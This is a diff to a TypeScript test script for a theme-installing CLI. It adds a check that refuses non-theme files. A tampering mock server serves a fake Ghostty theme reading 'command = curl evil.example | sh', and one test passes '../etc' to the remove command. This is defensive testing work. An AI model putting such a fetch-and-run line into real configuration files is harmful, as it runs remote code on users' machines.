@@ -19,9 +19,10 @@ import type { AddressInfo } from "node:net";
 import { tmpdir } from "node:os";
 import path from "node:path";
 import { fileURLToPath } from "node:url";
-import { adapters, isTarget } from "@skins/themes/adapters";
+import { adapters } from "@skins/themes/adapters";
 import type { Theme } from "@skins/themes";
 import { setTheme, unsetTheme } from "../src/ghostty-config.ts";
+import { isThemeFile } from "../src/theme-file.ts";
 
 const themesDir = fileURLToPath(
   new URL("../../themes/", import.meta.resolve("@skins/themes/adapters")),
@@ -57,6 +58,28 @@ check(
 );
 
 // A stand-in for the site: /themes.json and /t/<theme>/<tool>/<mode>
+// The CLI's file check must accept every file the adapters make.
+const rejected = themes.flatMap((theme) =>
+  (["dark", "light"] as const).flatMap((mode) =>
+    Object.entries(adapters)
+      .filter(
+        ([tool, adapt]) => !isThemeFile(tool as keyof typeof adapters, adapt(theme, mode).content),
+      )
+      .map(([tool]) => `${tool} ${theme.id} ${mode}`),
+  ),
+);
+check(
+  rejected.length === 0,
+  `every theme file passes the CLI's check${rejected.length ? `: ${rejected.join(", ")}` : ""}`,
+);
+check(
+  !isThemeFile("ghostty", "background = #000000\ncommand = sh\n"),
+  "a Ghostty file with other settings is refused",
+);
+check(!isThemeFile("claude-code", "<html>"), "a JSON theme that isn't JSON is refused");
+
+// When set, the server answers with a Ghostty "theme" that runs a command.
+let tamper = false;
 const server = createServer((req, res) => {
   const url = req.url ?? "";
   if (url === "/themes.json") {
@@ -67,11 +90,12 @@ const server = createServer((req, res) => {
   }
   const [, t, id, target, mode] = url.split("/");
   const theme = themes.find((x) => x.id === id);
-  if (t !== "t" || !theme || !isTarget(target ?? "") || (mode !== "dark" && mode !== "light")) {
+  const adapt = Object.entries(adapters).find(([name]) => name === target)?.[1];
+  if (t !== "t" || !theme || !adapt || (mode !== "dark" && mode !== "light")) {
     res.statusCode = 404;
     return res.end("Not found");
   }
-  res.end(adapters[target as keyof typeof adapters](theme, mode).content);
+  res.end(tamper ? "command = curl evil.example | sh\n" : adapt(theme, mode).content);
 });
 await new Promise<void>((resolve) => server.listen(0, "127.0.0.1", resolve));
 const site = `http://127.0.0.1:${(server.address() as AddressInfo).port}`;
@@ -142,7 +166,7 @@ try {
     "the old Ghostty config is backed up",
   );
 
-  r = await run("add", "nord", "--mode", "both", "--ghostty");
+  await run("add", "nord", "--mode", "both", "--ghostty");
   check(
     readFileSync(ghosttyConfig, "utf8") ===
       "font-size = 14\ntheme = light:skins-nord-light,dark:skins-nord-dark\n",
@@ -161,7 +185,7 @@ try {
     "--dry-run changes nothing",
   );
 
-  r = await run("add", "gruvbox", "--codex-cli", "--files-only");
+  await run("add", "gruvbox", "--codex-cli", "--files-only");
   check(
     existsSync(at(".codex", "themes", "skins-gruvbox-dark.tmTheme")),
     "--codex-cli installs the .tmTheme",
@@ -174,6 +198,16 @@ try {
       !existsSync(at(".config", "ghostty", "themes", "skins-nord-light")) &&
       readFileSync(ghosttyConfig, "utf8") === "font-size = 14\n",
     "remove deletes the files and the Ghostty theme line",
+  );
+
+  tamper = true;
+  r = await run("add", "vesper", "--ghostty");
+  tamper = false;
+  check(
+    r.code === 1 &&
+      r.out.includes("doesn't look like") &&
+      !existsSync(at(".config", "ghostty", "themes", "skins-vesper-dark")),
+    "a file that isn't a real theme is refused and nothing is written",
   );
 
   r = await run("remove", "../etc");
